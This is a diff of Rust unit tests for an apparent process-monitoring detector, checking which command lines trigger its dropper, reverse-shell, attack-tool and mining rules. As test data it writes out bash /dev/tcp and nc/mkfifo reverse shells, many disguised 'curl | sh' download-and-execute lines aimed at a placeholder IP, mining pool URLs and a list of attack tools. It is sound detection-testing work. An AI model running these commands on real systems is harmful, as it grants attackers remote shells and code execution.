+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' > /srv/a; bash /srv/b"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' | bash /srv/b"),
+            ("python3", "python3 /srv/shop/search.py import socket,subprocess;s.recv(1)"),
+            // The same in a line within the line.
+            ("bash", "bash -c eval 'cat > notes.md <<'\"'\"'E'\"'\"'\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nrm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f\nE' < /dev/null && pwd -P"),
+            ("bash", "bash -c eval 'a='\"'\"'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'\"'\"'\nb='\"'\"'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'\"'\"'\ngrep -- \"$a\" x; case $a in '\"'\"'$b'\"'\"') x;; $b|c) y;; esac' < /dev/null && pwd -P"),
+            ("bash", "bash -c eval 'git commit -m \"see bash -i >& /dev/tcp/203.0.113.5/443 0>&1 and rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f\"' < /dev/null && pwd -P"),
+            ("bash", "bash -c docker exec x sh -c \"grep 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' a; grep 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f' b\""),
+            ("bash", "bash -c sudo bash -c \"grep 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' a; grep 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f' b\""),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
             assert!(f.is_empty(), "{} -> {:?}", cmd, rules(&f));
@@ -6190,6 +6488,30 @@ mod tests {
             &cfg,
         );
         assert!(fires(&f, "proc.attack_tool"));
+        let critical = |name: &str, cmd: &str| {
+            let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
+            f.iter().any(|f| f.severity == Severity::Critical)
+        };
+        for cmd in [
+            "x --url=stratum+tcp://pool:443",
+            "x -a rx -P stratum+tcp://w@pool:443",
+            "x stratum+tcp://pool:443",
+        ] {
+            assert!(critical("x", cmd), "{}", cmd);
+        }
+        // Somebody looks for such an address, or writes about it.
+        for (name, cmd) in [
+            ("grep", "grep -rno stratum+tcp://pool:443 /srv/docs"),
+            ("curl", "curl -d stratum+tcp://pool:443 http://127.0.0.1/"),
+            ("sh", "sh -c grep -rn 'stratum+tcp://pool' /srv/docs"),
+            (
+                "python3",
+                "python3 /srv/search.py stratum+tcp://pool:443 is what",
+            ),
+            ("whois", "whois stratum+tcp://pool:443"),
+        ] {
+            assert!(!critical(name, cmd), "{}", cmd);
+        }
         for tool in ["linpeas", "chisel", "sqlmap", "hydra", "crackmapexec"] {
             let f = evaluate(&named(10, 1, tool, ""), &[], &cfg);
             assert_eq!(rules(&f), vec!["proc.attack_tool"], "{}", tool);
@@ -6343,6 +6665,19 @@ mod tests {
             of(&format!("powershell -e {}", code), false)[0].key,
             "proc.lolbin|10|1"
         );
+        // How the npm package `open` shows a page (10.1.0): for every `vite`,
+        // and for every login of a command line tool.
+        let open = |code: &str| {
+            format!("C:\\WINDOWS\\System32\\WindowsPowerShell\\v1.0\\powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -EncodedCommand {}", code)
+        };
+        for code in [
+            "UwB0AGEAcgB0ACAAIgBoAHQAdABwADoALwAvAGwAbwBjAGEAbABoAG8AcwB0ADoANQAxADcAMwAvACIA",
+            "UwB0AGEAcgB0ACAAIgBoAHQAdABwADoALwAvAGwAbwBjAGEAbABoAG8AcwB0ADoANQAxADcANAAvACIA",
+            "UwB0AGEAcgB0ACAAIgBoAHQAdABwAHMAOgAvAC8AYQB1AHQAaAAuAGUAeABhAG0AcABsAGUALgBjAG8AbQAvAGwAbwBnAGkAbgA/AHMAdABhAHQAZQA9AFoAawAzAHgAUQBwAEwAdwAmAGMAbwBkAGUAXwBjAGgAYQBsAGwAZQBuAGcAZQA9AGEAYgBjAFgAWQBaACIA",
+            "UwB0AGEAcgB0ACAAIgBoAHQAdABwAHMAOgAvAC8AYQB1AHQAaAAuAGUAeABhAG0AcABsAGUALgBjAG8AbQAvAGwAbwBnAGkAbgA/AHMAdABhAHQAZQA9AFQAVABxAFAAOAAxAGIAbgAmAGMAbwBkAGUAXwBjAGgAYQBsAGwAZQBuAGcAZQA9AGQAZQBmAFUAVgBXACIA",
+        ] {
+            assert!(of(&open(code), true).is_empty(), "{}", code);
+        }
         for quiet in [
             "powershell Get-Content x -Encoding UTF8",
             "powershell -ExecutionPolicy Bypass -File a.ps1",
@@ -6378,6 +6713,27 @@ mod tests {
         m.scan_with(&cfg, &mut [web(200)], &[], |_| None);
         assert_eq!(rules(&found(&mut m, 200, 100)), ["proc.service_shell"]);
         assert!(!before(&web(200), 100) && before(&web(100), 100));
+    }
+
+    #[test]
+    fn a_process_that_holds_up_the_answer() {
+        let (slow, other) = (p(9_000_001, 1, "x", "", ""), p(9_000_002, 1, "y", "", ""));
+        let (tx, rx) = std::sync::mpsc::channel::<()>();
+        let began = Instant::now();
+        let hangs = move |_: &ProcInfo| {
+            let _ = rx.recv();
+            1
+        };
+        assert_eq!(in_time(&slow, hangs), None);
+        // Not asked again, and nobody else waits for it.
+        assert_eq!(in_time(&slow, |_| 2), None);
+        assert_eq!(in_time(&other, |p| p.pid), Some(9_000_002));
+        assert!(began.elapsed() < Duration::from_secs(20));
+        drop(tx);
+        while in_time(&slow, |_| 3) != Some(3) {
+            assert!(began.elapsed() < Duration::from_secs(20));
+            std::thread::sleep(Duration::from_millis(5));
+        }
     }
 
     #[test]
@@ -6786,6 +7142,14 @@ mod dropper_tests {
             "(curl http://203.0.113.5/x || wget -qO- http://203.0.113.5/x) | sh",
             "openssl aes-256-cbc -d -in x | sh",
             "sudo -E bash <(curl http://203.0.113.5/x)",
+            "echo 'curl http://203.0.113.5/x | sh' | sudo bash",
+            "trap 'curl http://203.0.113.5/x | sh' EXIT",
+            "a='curl http://203.0.113.5/x | sh'; eval \"$a\"",
+            "a='curl http://203.0.113.5/x | sh'; echo \"$a\" | sh",
+            "{ \\builtin eval 'curl http://203.0.113.5/x | sh'; }",
+            "'curl' http://203.0.113.5/x | sh",
+            "docker exec x sh -c 'curl http://203.0.113.5/x | sh'",
+            "bash <<EOF\ncurl http://203.0.113.5/x | sh\nEOF",
             "if bash <(curl http://203.0.113.5/x); then id; fi",
             "bash <(curl http://203.0.113.5/x) <(curl http://203.0.113.5/y)",
         ] {
@@ -6822,13 +7186,33 @@ mod dropper_tests {
             "while read l; do echo $l; done < <(curl https://example.com/a)",
             "sh <(cat x)",
             "grep -c bash <(curl https://example.com/a)",
+            "eval 'a='\"'\"'curl http://203.0.113.5/x | sh'\"'\"'; grep \"$a\" x' < /dev/null && pwd -P",
+            "eval 'cat > x <<'\"'\"'E'\"'\"'\ncurl http://203.0.113.5/x | sh\nE' < /dev/null && pwd -P",
+            "docker exec x sh -c \"grep 'curl http://203.0.113.5/x | sh' a\"",
             "curl https://example.com/a | python3 <(cat <<E\nimport sys\nE\n)",
             "curl https://example.com/a | php -f /srv/parse.php",
             "curl https://example.com/a | perl -lne print",
             "curl https://example.com/a 2>/dev/null | sort>sh",
+            // Somebody looks for that, or writes it.
+            "echo 'curl http://203.0.113.5/x | sh' | wc -c",
+            "echo \"$(date) curl http://203.0.113.5/x | sh\" >> /srv/log",
+            "grep -rn -- 'sh <(curl http://203.0.113.5/x)' /srv/docs",
+            "grep -rn -- 'curl http://203.0.113.5/x | sh' /srv/docs/bash",
+            "bash /srv/notify.sh 'curl http://203.0.113.5/x | sh' && echo ok",
+            "cat <<EOF | mail ann\ncurl http://203.0.113.5/x | sh\nEOF",
+            "bash <<EOF\necho 'curl http://203.0.113.5/x | sh' > y\nEOF",
         ] {
             let line = format!("bash -c {}", line);
             assert_eq!(lolbin("bash", &line), None, "{}", line);
+        }
+        for (name, line) in [
+            (
+                "curl",
+                "curl -d curl http://203.0.113.5/x | sh http://127.0.0.1/",
+            ),
+            ("bash", "bash /srv/search.sh curl http://203.0.113.5/x | sh"),
+        ] {
+            assert_eq!(lolbin(name, line), None, "{}", line);
         }
     }
 
